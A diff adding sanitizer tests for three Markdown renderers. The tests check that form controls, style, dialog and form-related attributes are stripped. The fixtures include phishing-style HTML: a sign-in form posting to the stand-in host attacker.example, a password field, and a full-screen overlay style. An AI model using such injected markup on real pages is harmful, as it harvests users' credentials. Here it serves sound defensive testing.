@@ -96,6 +96,39 @@ describe('renderMarkdown', () => {
   })
 })
 
+describe.each([
+  ['chat', renderMarkdown],
+  ['worker result', sanitizeRenderedMarkdown],
+  ['readout', renderReadoutMarkdown],
+])('%s Markdown safety', (_name, render) => {
+  it.each([
+    ['form', '<form action="https://attacker.example/c" method="post"><p>Sign in</p></form>'],
+    ['input', '<p>Password: <input name="p" type="password"></p>'],
+    ['button', '<p><button>Sign in</button></p>'],
+    ['select', '<p><select><option>Choose</option></select></p>'],
+    ['textarea', '<p><textarea>Password</textarea></p>'],
+    ['option', '<p><option>Choose</option></p>'],
+    ['style', '<p>Message</p><style>body { visibility: hidden }</style>'],
+    ['dialog', '<dialog open>Session expired</dialog>'],
+  ])('strips the %s element', (tag, markup) => {
+    const template = document.createElement('template')
+    template.innerHTML = render(markup)
+    expect(template.content.querySelector(tag)).toBeNull()
+  })
+
+  it.each([
+    ['style', 'position:fixed;inset:0'],
+    ['action', 'https://attacker.example/c'],
+    ['formaction', 'https://attacker.example/c'],
+    ['method', 'post'],
+  ])('strips the %s attribute from retained content', (attribute, value) => {
+    const template = document.createElement('template')
+    template.innerHTML = render(`<p ${attribute}="${value}"><strong>Message</strong></p>`)
+    expect(template.content.querySelector(`[${attribute}]`)).toBeNull()
+    expect(template.content.querySelector('p strong')?.textContent).toBe('Message')
+  })
+})
+
 describe('linkifyCodePaths', () => {
   it('links a path-like token inside a code span', () => {
     const out = linkifyCodePaths('see <code>apps/web/src/derive.ts</code> now')
